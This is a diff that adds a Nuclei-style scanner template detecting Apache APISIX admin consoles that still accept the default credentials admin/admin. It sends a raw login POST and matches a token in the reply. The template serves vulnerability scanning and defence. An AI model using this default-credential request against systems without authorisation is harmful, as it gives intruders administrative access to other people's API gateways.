@@ -1,0 +1,55 @@
+id: apisix-default-login
+name: Apache Apisix Admin - Default Login
+author: pdteam
+severity: high
+description: An Apache Apisix default admin login was discovered.
+tags:
+- apisix
+- apache
+- default-login
+- vuln
+- nuclei
+references:
+- https://apisix.apache.org/
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /apisix/admin/user/login HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept: application/json
+
+    Authorization:
+
+    Content-Type: application/json;charset=UTF-8
+
+
+    {"username":"{{user}}","password":"{{pass}}"}'
+  attack: pitchfork
+  payloads:
+    user:
+    - admin
+    pass:
+    - admin
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"data":'
+    - '"token":'
+    - '{"code":0'
+  - type: word
+    part: header
+    words:
+    - application/json
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
